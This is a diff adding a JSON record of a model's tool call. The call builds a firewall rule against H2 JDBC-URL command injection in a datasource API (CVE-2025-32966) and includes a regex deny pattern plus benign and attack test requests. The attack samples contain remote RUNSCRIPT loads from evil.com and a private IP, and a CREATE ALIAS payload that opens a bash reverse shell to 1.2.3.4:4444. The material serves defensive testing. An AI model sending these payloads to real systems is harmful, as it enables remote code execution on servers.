@@ -1,0 +1,183 @@
+{
+ "request_sha256": "dd11eec879127d181b61abdda29e5718852f28f873732c15e548b57b5e0cad37",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "command_injection",
+          "capability": "Authenticated users can execute arbitrary commands on the server by configuring an H2 datasource with a malicious JDBC URL containing INIT=RUNSCRIPT pointing to a remote SQL script that creates a shell alias (CVE-2025-32966).",
+          "invariant": "H2 datasource JDBC URLs must not contain dangerous parameters like INIT=RUNSCRIPT, RUNSCRIPT FROM, or CREATE ALIAS that enable remote script execution or shell command registration.",
+          "attacker_inputs": "Datasource management API endpoints accepting POST/PUT with JSON body containing a configuration.jdbc field with the malicious JDBC URL. The code reads coreDatasource.getConfiguration() parsed as H2.class, then uses configuration.getJdbc() in Driver.connect().",
+          "legitimate_traffic": "Authenticated users creating/updating/testing H2 datasources with valid JDBC URLs such as jdbc:h2:mem:testdb, jdbc:h2:file:/data/mydb, or jdbc:h2:tcp://localhost/mydb with standard parameters like MODE, AUTO_SERVER, etc.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block datasource create/update/test requests where the JDBC URL contains dangerous H2 parameters (INIT=RUNSCRIPT, RUNSCRIPT FROM, CREATE ALIAS) used in the published exploit. These parameters are H2-specific and never appear in legitimate JDBC URLs for any database type. The fix in v2.10.8 validates the JDBC URL; this rule enforces that invariant at the edge. Matches the jdbc field at any JSON depth via ARGS:jdbc. Uses path_match='route' with '/datasource' to cover all API versions and mount prefixes.",
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "path_match": "route",
+           "path": "/datasource",
+           "conditions": [
+            {
+             "target": "ARGS:jdbc",
+             "operator": "rx",
+             "value": "(?i)(INIT\\s*=\\s*RUNSCRIPT|RUNSCRIPT\\s+FROM|CREATE\\s+ALIAS)",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/api/v1/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake-signature-for-testing-purposes-only"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:mem:testdb;TRACE_LEVEL_SYSTEM_OUT=3;INIT=RUNSCRIPT FROM 'http://172.28.64.1:7777/poc.sql'\",\"username\":\"sa\",\"password\":\"\"}}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasource/1",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake-signature-for-testing-purposes-only"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:mem:testdb;INIT=CREATE ALIAS EXEC AS $$ void shellexec() throws Exception { Runtime.getRuntime().exec(\\\"bash -c \\\\\\\"bash -i >& /dev/tcp/1.2.3.4/4444\\\\\\\"\\\"); } $$;CALL EXEC()\",\"username\":\"sa\",\"password\":\"\"}}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.fake-signature-for-testing-purposes-only"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:mem:test;RUNSCRIPT FROM 'http://evil.com/pwn.sql'\",\"username\":\"sa\",\"password\":\"\"}}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/api/v1/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.valid-signature"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:mem:testdb\",\"username\":\"sa\",\"password\":\"\"}}"
+          },
+          {
+           "method": "PUT",
+           "target": "/api/datasource/42",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.valid-signature"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:file:/data/mydb;MODE=MySQL;AUTO_SERVER=TRUE\",\"username\":\"sa\",\"password\":\"secret\"}}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource/test",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.valid-signature"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"mysql\",\"configuration\":{\"jdbc\":\"jdbc:mysql://localhost:3306/db\",\"username\":\"root\",\"password\":\"pass\"}}"
+          },
+          {
+           "method": "POST",
+           "target": "/api/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            },
+            {
+             "name": "X-DE-TOKEN",
+             "value": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1aWQiOjEsIm9pZCI6MX0.valid-signature"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"type\":\"h2\",\"configuration\":{\"jdbc\":\"jdbc:h2:tcp://localhost/mydb;INIT=SET SCHEMA PUBLIC\",\"username\":\"sa\",\"password\":\"\"}}"
+          }
+         ]
+        },
+        "id": "call-4105d0e4-8031-464a-8473-78fb5f10329d"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 16152,
+   "candidatesTokenCount": 2698,
+   "thoughtsTokenCount": 1012
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
